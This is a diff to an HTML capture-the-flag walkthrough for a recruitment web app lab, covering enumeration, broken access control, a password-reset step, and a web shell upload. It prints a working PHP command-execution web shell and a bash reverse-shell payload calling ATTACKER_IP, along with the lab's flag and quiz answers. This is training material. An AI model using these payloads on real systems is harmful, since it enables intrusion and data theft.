@@ -37,8 +37,8 @@ hr:after{content:"\00b7 \00b7 \00b7";letter-spacing:.4em}
 <p>The scan reveals four interesting services:</p>
 <ul><li><code>22/tcp</code> — ssh — OpenSSH 9.6p1</li><li><code>80/tcp</code> — http — Apache httpd 2.4.58 (Ubuntu), the RecruitX app</li><li><code>3306/tcp</code> — mysql — MySQL</li><li><code>8080/tcp</code> — http — Apache default page</li></ul>
 <p>The primary web app lives on port 80. Let’s confirm the stack with a quick header grab:</p>
-<pre><code>curl -I http://MACHINE_IP</code></pre>
-<pre><code>HTTP/1.1 200 OK
+<pre><code>curl -I http://MACHINE_IP
+HTTP/1.1 200 OK
 Server: Apache/2.4.58 (Ubuntu)
 Set-Cookie: PHPSESSID=...; path=/
 Content-Type: text/html; charset=UTF-8</code></pre>
@@ -66,8 +66,8 @@ Content-Type: text/html; charset=UTF-8</code></pre>
 /data             (Status: 301)
 /test             (Status: 301)</code></pre>
 <p>Several of these are juicy: an <code>/admin</code> area, an <code>/api</code> directory, an <code>/uploads</code> folder, and a password <code>reset.php</code> page. Browsing to the API root leaks its own structure:</p>
-<pre><code>curl http://MACHINE_IP/api/</code></pre>
-<pre><code>{&quot;endpoints&quot;:[&quot;/api/user&quot;,&quot;/api/jobs&quot;,&quot;/api/applications&quot;]}</code></pre>
+<pre><code>curl http://MACHINE_IP/api/
+{&quot;endpoints&quot;:[&quot;/api/user&quot;,&quot;/api/jobs&quot;,&quot;/api/applications&quot;]}</code></pre>
 <p>That index listing is an information-disclosure issue in its own right — the API is happily advertising every endpoint it exposes. We’ll come back to <code>/api/user</code> shortly. To interact with the app as a normal user, register an account; for this walkthrough we use the test credentials <code>testuser@fake.thm</code> / <code>Password123</code>.</p>
 <blockquote><p><strong>What is the path to the password reset page?</strong> <code>/reset.php</code></p></blockquote>
 <hr>
@@ -77,10 +77,10 @@ Content-Type: text/html; charset=UTF-8</code></pre>
   &quot;http://MACHINE_IP/profile.php?id=1&quot;</code></pre>
 <p>The page cheerfully returns another user’s profile — <strong>Sarah Mitchell</strong> (<code>s.mitchell@recruitx.thm</code>), whose role is listed as <strong>administrator</strong>. We’ve just read an admin’s details as a brand-new, unprivileged user.</p>
 <p>It gets worse. Remember the <code>/api/user</code> endpoint the API advertised? It doesn’t even require a session:</p>
-<pre><code>curl -s &quot;http://MACHINE_IP/api/user?id=1&quot;</code></pre>
-<pre><code>{&quot;id&quot;:1,&quot;name&quot;:&quot;Sarah Mitchell&quot;,&quot;email&quot;:&quot;s.mitchell@recruitx.thm&quot;,&quot;role&quot;:&quot;administrator&quot;,...}</code></pre>
-<pre><code>curl -s &quot;http://MACHINE_IP/api/user?id=2&quot;</code></pre>
-<pre><code>{&quot;id&quot;:2,&quot;name&quot;:&quot;James Crawford&quot;,&quot;email&quot;:&quot;j.crawford@recruitx.thm&quot;,&quot;role&quot;:&quot;hiring_manager&quot;,...}</code></pre>
+<pre><code>curl -s &quot;http://MACHINE_IP/api/user?id=1&quot;
+{&quot;id&quot;:1,&quot;name&quot;:&quot;Sarah Mitchell&quot;,&quot;email&quot;:&quot;s.mitchell@recruitx.thm&quot;,&quot;role&quot;:&quot;administrator&quot;,...}
+curl -s &quot;http://MACHINE_IP/api/user?id=2&quot;
+{&quot;id&quot;:2,&quot;name&quot;:&quot;James Crawford&quot;,&quot;email&quot;:&quot;j.crawford@recruitx.thm&quot;,&quot;role&quot;:&quot;hiring_manager&quot;,...}</code></pre>
 <p>So the same broken access control exists in <em>two</em> places — the web UI and the unauthenticated API. We now have a full roster of valid users, their email addresses, and their roles. The administrator account (<code>s.mitchell@recruitx.thm</code>) is our next target.</p>
 <blockquote><p><strong>What is the name of the administrator user?</strong> <code>Sarah Mitchell</code></p><p><strong>What role does James Crawford hold?</strong> <code>hiring_manager</code></p></blockquote>
 <hr>
@@ -109,13 +109,13 @@ Your reset token is: 784512</code></pre>
 <p>With a server-side filter bypass and a known upload path, the finish line is a web shell. Create a minimal command-execution shell as <code>shell.phtml</code>:</p>
 <pre><code>&lt;?php if(isset($_GET[&#x27;cmd&#x27;])){echo &quot;&lt;pre&gt;&quot;.shell_exec($_GET[&#x27;cmd&#x27;]).&quot;&lt;/pre&gt;&quot;;} ?&gt;</code></pre>
 <p>Upload it through <code>/admin/upload.php</code> (intercepting in Burp if the UI’s <code>accept</code> filter gives you trouble selecting the file), then invoke it with a command:</p>
-<pre><code>curl &quot;http://MACHINE_IP/uploads/documents/shell.phtml?cmd=id&quot;</code></pre>
-<pre><code>uid=33(www-data) gid=33(www-data) groups=33(www-data)</code></pre>
+<pre><code>curl &quot;http://MACHINE_IP/uploads/documents/shell.phtml?cmd=id&quot;
+uid=33(www-data) gid=33(www-data) groups=33(www-data)</code></pre>
 <p>We have code execution as the <strong>www-data</strong> web server user. Grab the flag and confirm the hostname (both visible in the terminal screenshot above):</p>
-<pre><code>curl &quot;http://MACHINE_IP/uploads/documents/shell.phtml?cmd=cat%20/var/www/flag.txt&quot;</code></pre>
-<pre><code>THM{ch41n3d_vulns_4r3_d3v4st4t1ng}</code></pre>
-<pre><code>curl &quot;http://MACHINE_IP/uploads/documents/shell.phtml?cmd=hostname&quot;</code></pre>
-<pre><code>recruitx-prod</code></pre>
+<pre><code>curl &quot;http://MACHINE_IP/uploads/documents/shell.phtml?cmd=cat%20/var/www/flag.txt&quot;
+THM{ch41n3d_vulns_4r3_d3v4st4t1ng}
+curl &quot;http://MACHINE_IP/uploads/documents/shell.phtml?cmd=hostname&quot;
+recruitx-prod</code></pre>
 <p>A GET-parameter web shell is noisy and fragile, so in a real engagement we’d upgrade to an interactive reverse shell. Start a listener on the attacker box with <code>nc -lvnp 4444</code>, then trigger a URL-encoded bash reverse-shell payload through the web shell (substituting your AttackBox IP):</p>
 <pre><code>curl &quot;http://MACHINE_IP/uploads/documents/shell.phtml?cmd=$(python3 -c &#x27;import urllib.parse;print(urllib.parse.quote(&quot;bash -c \&quot;bash -i &gt;&amp; /dev/tcp/ATTACKER_IP/4444 0&gt;&amp;1\&quot;&quot;))&#x27;)&quot;</code></pre>
 <blockquote><p><strong>What user does the web shell run as?</strong> <code>www-data</code></p><p><strong>What is the hostname of the target server?</strong> <code>recruitx-prod</code></p><p><strong>What is the flag?</strong> <code>THM{ch41n3d_vulns_4r3_d3v4st4t1ng}</code></p></blockquote>
